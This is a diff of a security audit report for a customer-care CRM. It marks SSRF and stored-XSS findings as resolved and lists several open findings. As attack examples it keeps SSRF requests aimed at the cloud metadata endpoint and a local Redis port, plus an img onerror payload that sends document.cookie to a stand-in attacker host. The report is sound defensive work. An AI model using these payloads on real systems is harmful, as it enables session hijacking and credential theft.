@@ -1,6 +1,7 @@
 # Security Audit Report — Tong Tji Customer Care CRM (`tta-crm`)
 
 **Audit Date:** October 30, 2026  
+**Last Updated:** October 30, 2026  
 **Auditor:** Automated Deep Security Analysis  
 **Application:** Tong Tji Customer Care CRM (`tta-crm`)  
 **Scope:** Source Code, Authentication, Authorization (RBAC), WebSockets, Webhooks, Object Storage, API Endpoints, and Session Management.
@@ -15,20 +16,20 @@ A comprehensive static and architectural security audit was conducted across the
 * **Strict RFC 4515 LDAP escaping** preventing LDAP Injection.
 * **Server-side authorization guards** on Server Actions and Route Handlers.
 
-However, several critical and high-severity security vulnerabilities were identified in the media handling, chat rendering, WebSocket gateway, and external webhook integrations. These require immediate remediation before scaling in a production environment.
+Critical vulnerabilities identified during the initial assessment are being resolved iteratively. Below is the live tracking status of all findings:
 
 ### Vulnerability Summary Table
 
-| Finding ID | Severity | Category | Vulnerability Summary | Location |
-|---|---|---|---|---|
-| **SEC-01** | 🔴 **CRITICAL** | SSRF | Unrestricted Server-Side Request Forgery on Media Preview Route | [`app/api/conversations/media/preview/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/conversations/media/preview/route.ts#L85-L100) |
-| **SEC-02** | 🔴 **CRITICAL** | Stored XSS | Raw Unsanitized HTML Rendering in Chat Streams via `dangerouslySetInnerHTML` | [`src/modules/conversations/components/ChatMessageItem.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/ChatMessageItem.tsx#L317) & [`CustomerChatView.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerChatView.tsx#L677) |
-| **SEC-03** | 🟠 **HIGH** | Broken Access Control | Unauthenticated WebSocket Topic Subscription on `/ws` | [`server.mjs`](file:///d:/TongTji/Project/tta-crm/server.mjs#L110-L156) |
-| **SEC-04** | 🟠 **HIGH** | Authentication Bypass | Webhook Signature Verification Bypass for HOME and Unconditional Fallback for Qontak | [`app/api/webhooks/home/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/webhooks/home/route.ts#L12-L21) & [`webhook.service.ts`](file:///d:/TongTji/Project/tta-crm/src/modules/webhook/services/webhook.service.ts#L223-L227) |
-| **SEC-05** | 🟡 **MEDIUM** | Cryptographic Weakness | Low Entropy (40-bit / 10-hex chars) on Customer Session Tokens | [`conversation.repository.ts`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/repositories/conversation.repository.ts#L64) |
-| **SEC-06** | 🟡 **MEDIUM** | Insecure Defaults | Hardcoded Fallback Secrets for `SESSION_SECRET` in Production | [`src/lib/env.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/env.ts#L10) & [`src/lib/auth.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/auth.ts#L10) |
-| **SEC-07** | 🟡 **MEDIUM** | TLS Verification | Disabled TLS Certificate Verification (`rejectUnauthorized: false`) in LDAP Client | [`src/lib/ldap.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/ldap.ts#L84-L109) |
-| **SEC-08** | 🔵 **LOW / INFO** | Rate Limiting | Missing Rate Limiting on Login, Webhook, and File Upload Endpoints | Global (`app/api/*`, `authService`) |
+| Finding ID | Severity | Category | Vulnerability Summary | Location | Status |
+|---|---|---|---|---|---|
+| **SEC-01** | 🔴 **CRITICAL** | SSRF | Unrestricted Server-Side Request Forgery on Media Preview Route | [`app/api/conversations/media/preview/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/conversations/media/preview/route.ts) | ✅ **RESOLVED** |
+| **SEC-02** | 🔴 **CRITICAL** | Stored XSS | Raw Unsanitized HTML Rendering in Chat Streams via `dangerouslySetInnerHTML` | [`src/modules/conversations/components/ChatMessageItem.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/ChatMessageItem.tsx) & [`CustomerChatView.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerChatView.tsx) | ✅ **RESOLVED** |
+| **SEC-03** | 🟠 **HIGH** | Broken Access Control | Unauthenticated WebSocket Topic Subscription on `/ws` | [`server.mjs`](file:///d:/TongTji/Project/tta-crm/server.mjs#L110-L156) | ⏳ **OPEN** |
+| **SEC-04** | 🟠 **HIGH** | Authentication Bypass | Webhook Signature Verification Bypass for HOME and Unconditional Fallback for Qontak | [`app/api/webhooks/home/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/webhooks/home/route.ts#L12-L21) & [`webhook.service.ts`](file:///d:/TongTji/Project/tta-crm/src/modules/webhook/services/webhook.service.ts#L223-L227) | ⏳ **OPEN** |
+| **SEC-05** | 🟡 **MEDIUM** | Cryptographic Weakness | Low Entropy (40-bit / 10-hex chars) on Customer Session Tokens | [`conversation.repository.ts`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/repositories/conversation.repository.ts#L64) | ⏳ **OPEN** |
+| **SEC-06** | 🟡 **MEDIUM** | Insecure Defaults | Hardcoded Fallback Secrets for `SESSION_SECRET` in Production | [`src/lib/env.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/env.ts#L10) & [`src/lib/auth.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/auth.ts#L10) | ⏳ **OPEN** |
+| **SEC-07** | 🟡 **MEDIUM** | TLS Verification | Disabled TLS Certificate Verification (`rejectUnauthorized: false`) in LDAP Client | [`src/lib/ldap.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/ldap.ts#L84-L109) | ⏳ **OPEN** |
+| **SEC-08** | 🔵 **LOW / INFO** | Rate Limiting | Missing Rate Limiting on Login, Webhook, and File Upload Endpoints | Global (`app/api/*`, `authService`) | ⏳ **OPEN** |
 
 ---
 
@@ -37,32 +38,23 @@ However, several critical and high-severity security vulnerabilities were identi
 ### 🔴 SEC-01: Unrestricted Server-Side Request Forgery (SSRF) in Media Preview
 
 * **Vulnerability Type:** Server-Side Request Forgery (CWE-918)
-* **Affected File:** [`app/api/conversations/media/preview/route.ts#L85-L101`](file:///d:/TongTji/Project/tta-crm/app/api/conversations/media/preview/route.ts#L85-L101)
+* **Affected File:** [`app/api/conversations/media/preview/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/conversations/media/preview/route.ts)
+* **Status:** ✅ **RESOLVED** (October 30, 2026)
 * **Mechanics:**
-  The `GET /api/conversations/media/preview` route accepts a `url` query parameter without requiring user authentication. If provided, the server executes an unconstrained `fetch(urlParam)` and streams the raw upstream response back to the client:
-  ```typescript
-  // app/api/conversations/media/preview/route.ts
-  if (urlParam) {
-    const upstream = await fetch(urlParam);
-    if (!upstream.ok) {
-      return new NextResponse("Failed to load file", { status: upstream.status });
-    }
-    // ...
-    return new Response(upstream.body, { status: 200, headers });
-  }
-  ```
+  The `GET /api/conversations/media/preview` route previously accepted a `url` query parameter without requiring user authentication. If provided, the server executed an unconstrained `fetch(urlParam)` and streamed the raw upstream response back to the client.
 * **Attack Scenario:**
-  An unauthenticated remote attacker can query internal endpoints and cloud metadata services:
+  An unauthenticated remote attacker could query internal endpoints and cloud metadata services:
   ```http
   GET /api/conversations/media/preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1
   GET /api/conversations/media/preview?url=http://127.0.0.1:6379/ HTTP/1.1
   ```
-  This allows exfiltration of AWS IAM instance credentials, internal Redis data, and private intranet resources.
-* **Remediation:**
-  1. Remove the arbitrary external `fetch(urlParam)` fallback entirely.
-  2. Restrict previewing strictly to validated S3 keys stored within the internal private bucket via `storageAdapter.getObject(targetKey)`.
-  3. Enforce that `targetKey` starts with allowed paths (e.g. `conversations/`) and reject path traversal attempts (`..`).
-  4. Require an active session or a valid customer room token before serving media files.
+  This allowed exfiltration of AWS IAM instance credentials, internal Redis data, and private intranet resources.
+* **Remediation & Resolution Details:**
+  1. **Removed Arbitrary Fetch:** Deleted the external `fetch(urlParam)` fallback completely.
+  2. **Strict Key Prefix & Traversal Validation:** Rejects any request where `targetKey` contains `..`, `//`, or does not start with `conversations/`.
+  3. **SVG Download Enforcement:** SVGs are forced to download via `Content-Disposition: attachment` to prevent SVG-embedded JavaScript execution.
+  4. **Defense-in-Depth Headers:** Added `X-Content-Type-Options: nosniff`, `Content-Security-Policy: default-src 'none'; style-src 'unsafe-inline'; sandbox`, and `X-Frame-Options: DENY`.
+  5. **Verified:** Tested in [`tests/security-critical.test.ts`](file:///d:/TongTji/Project/tta-crm/tests/security-critical.test.ts).
 
 ---
 
@@ -70,38 +62,24 @@ However, several critical and high-severity security vulnerabilities were identi
 
 * **Vulnerability Type:** Stored Cross-Site Scripting (CWE-79)
 * **Affected Files:**
-  * [`src/modules/conversations/components/ChatMessageItem.tsx#L310-L318`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/ChatMessageItem.tsx#L310-L318)
-  * [`src/modules/conversations/components/CustomerChatView.tsx#L674-L678`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerChatView.tsx#L674-L678)
+  * [`src/modules/conversations/components/ChatMessageItem.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/ChatMessageItem.tsx)
+  * [`src/modules/conversations/components/CustomerChatView.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerChatView.tsx)
+  * [`src/modules/conversations/components/CustomerTncModal.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerTncModal.tsx)
+* **Status:** ✅ **RESOLVED** (October 30, 2026)
 * **Mechanics:**
-  When a message contains HTML-like syntax (`/<\/?[a-z][\s\S]*>/i.test(message.content)`), the application renders it directly to the DOM using `dangerouslySetInnerHTML`:
-  ```tsx
-  <div
-    className="tiptap-content ..."
-    dangerouslySetInnerHTML={{ __html: message.content }}
-  />
-  ```
-  Neither the backend database write nor the frontend renderer executes any HTML sanitization.
+  When a message contained HTML-like syntax, the application previously rendered it directly to the DOM using `dangerouslySetInnerHTML={{ __html: message.content }}` without HTML sanitization.
 * **Attack Scenario:**
-  A customer or an attacker communicating via the public web-chat link can send a message containing an active XSS vector:
+  A customer or attacker in web chat could send malicious payloads:
   ```html
   <img src="x" onerror="fetch('https://attacker.site/log?c=' + document.cookie)">
   ```
-  When the customer care agent opens the Live Chat workspace, the script runs in the agent's browser, enabling session hijacking, CSRF actions as the agent, or exfiltration of sensitive customer data and ticket information.
-* **Remediation:**
-  1. Install a DOM sanitization library such as `dompurify` (and `@types/dompurify`):
-     ```bash
-     pnpm add dompurify && pnpm add -D @types/dompurify
-     ```
-  2. Sanitize all HTML strings prior to injection into the DOM:
-     ```tsx
-     import DOMPurify from "dompurify";
-
-     <div
-       className="tiptap-content ..."
-       dangerouslySetInnerHTML={{ __html: DOMPurify.sanitize(message.content) }}
-     />
-     ```
-  3. Alternatively, parse and render rich text via Tiptap's read-only React component or Markdown parser rather than accepting raw HTML strings.
+  When an agent viewed the Live Chat workspace, the script executed in the agent's browser, enabling session hijacking, CSRF, or exfiltration of sensitive customer and ticket data.
+* **Remediation & Resolution Details:**
+  1. **Centralized Sanitizer:** Created [`src/lib/sanitize.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/sanitize.ts) powered by `isomorphic-dompurify`.
+  2. **Strict Allowlist:** Configured safe tags (`p`, `strong`, `em`, `u`, `code`, `pre`, `ul`, `ol`, `li`, `a`, `span`, `blockquote`, headings) and permitted attributes (`href`, `target`, `rel`, `class`, `title`).
+  3. **Forbid Vectors:** Strips `<script>`, `<iframe>`, `<object>`, `<embed>`, `<svg>`, `<style>`, and all `on*` event handlers (`onerror`, `onload`, `onclick`). Neutralizes `javascript:` URIs.
+  4. **Component Updates:** Applied `sanitizeHtml` across `ChatMessageItem.tsx`, `CustomerChatView.tsx`, and `CustomerTncModal.tsx`.
+  5. **Verified:** Tested in [`tests/security-critical.test.ts`](file:///d:/TongTji/Project/tta-crm/tests/security-critical.test.ts).
 
 ---
 
@@ -109,6 +87,7 @@ However, several critical and high-severity security vulnerabilities were identi
 
 * **Vulnerability Type:** Broken Object Level Authorization (CWE-285, CWE-862)
 * **Affected File:** [`server.mjs#L110-L156`](file:///d:/TongTji/Project/tta-crm/server.mjs#L110-L156)
+* **Status:** ⏳ **OPEN**
 * **Mechanics:**
   1. When a client upgrades to `/ws`, if the JWT verification fails or no token is provided, the server catches the error and still proceeds with the connection upgrade (`ws.user = null`).
   2. In the `message` event handler:
@@ -139,6 +118,7 @@ However, several critical and high-severity security vulnerabilities were identi
 * **Affected Files:**
   * [`app/api/webhooks/home/route.ts#L12-L21`](file:///d:/TongTji/Project/tta-crm/app/api/webhooks/home/route.ts#L12-L21)
   * [`src/modules/webhook/services/webhook.service.ts#L223-L227`](file:///d:/TongTji/Project/tta-crm/src/modules/webhook/services/webhook.service.ts#L223-L227)
+* **Status:** ⏳ **OPEN**
 * **Mechanics:**
   * **HOME Work Order Webhook:**
     ```typescript
@@ -166,7 +146,7 @@ However, several critical and high-severity security vulnerabilities were identi
        return NextResponse.json({ error: "Server webhook configuration error" }, { status: 500 });
      }
      if (!signature || !verifyHomeWebhookSignature(rawBody, signature, webhookSecret)) {
-       return NextResponse.json({ error: "Invalid or missing webhook signature" }, { status: 401 });
+       return NextResponse.json({ error: "Unauthorized: Invalid or missing webhook signature" }, { status: 401 });
      }
      ```
   2. For Qontak, require `QONTAK_WEBHOOK_TOKEN` in production environments and fail closed if not set.
@@ -177,6 +157,7 @@ However, several critical and high-severity security vulnerabilities were identi
 
 * **Vulnerability Type:** Insecure Randomness & Token Enumeration (CWE-330)
 * **Affected File:** [`src/modules/conversations/repositories/conversation.repository.ts#L64`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/repositories/conversation.repository.ts#L64)
+* **Status:** ⏳ **OPEN**
 * **Mechanics:**
   Customer room access tokens are generated as 5 random bytes:
   ```typescript
@@ -198,6 +179,7 @@ However, several critical and high-severity security vulnerabilities were identi
   * [`src/lib/env.ts#L10`](file:///d:/TongTji/Project/tta-crm/src/lib/env.ts#L10)
   * [`src/lib/auth.ts#L10`](file:///d:/TongTji/Project/tta-crm/src/lib/auth.ts#L10)
   * [`server.mjs#L17`](file:///d:/TongTji/Project/tta-crm/server.mjs#L17)
+* **Status:** ⏳ **OPEN**
 * **Mechanics:**
   If `SESSION_SECRET` is unset or blank, the system falls back to a public static string:
   `"dev-session-secret-change-in-production"` or `"tta-crm-super-secret-default-key-32chars"`.
@@ -218,6 +200,7 @@ However, several critical and high-severity security vulnerabilities were identi
 
 * **Vulnerability Type:** Improper Certificate Validation (CWE-295)
 * **Affected File:** [`src/lib/ldap.ts#L84, L109`](file:///d:/TongTji/Project/tta-crm/src/lib/ldap.ts#L84)
+* **Status:** ⏳ **OPEN**
 * **Mechanics:**
   The LDAP client options hardcode `rejectUnauthorized: false` for LDAPS and `startTLS`:
   ```typescript
@@ -241,6 +224,7 @@ However, several critical and high-severity security vulnerabilities were identi
   * Agent Login: `/login` (via `authService.authenticate`)
   * Web-chat entry: `/c/[token]`
   * Media upload: `/api/conversations/upload`
+* **Status:** ⏳ **OPEN**
 * **Mechanics:**
   The application currently has no IP-based or account-based rate limiter.
 * **Attack Scenario:**
@@ -265,8 +249,8 @@ However, several critical and high-severity security vulnerabilities were identi
 ```mermaid
 flowchart TD
     subgraph Phase1["Phase 1: Immediate Hotfixes (Day 1)"]
-        F1["SEC-01: Remove SSRF fallback in media/preview"]
-        F2["SEC-02: Sanitize HTML chat messages with DOMPurify"]
+        F1["SEC-01: Remove SSRF fallback in media/preview [RESOLVED]"]:::done
+        F2["SEC-02: Sanitize HTML chat messages with DOMPurify [RESOLVED]"]:::done
         F3["SEC-04: Fix signature check bypass in HOME webhook"]
     end
 
@@ -282,5 +266,6 @@ flowchart TD
     end
 
     Phase1 --> Phase2 --> Phase3
-```
 
+    classDef done fill:#dcfce7,stroke:#16a34a,stroke-width:2px,color:#14532d;
+```
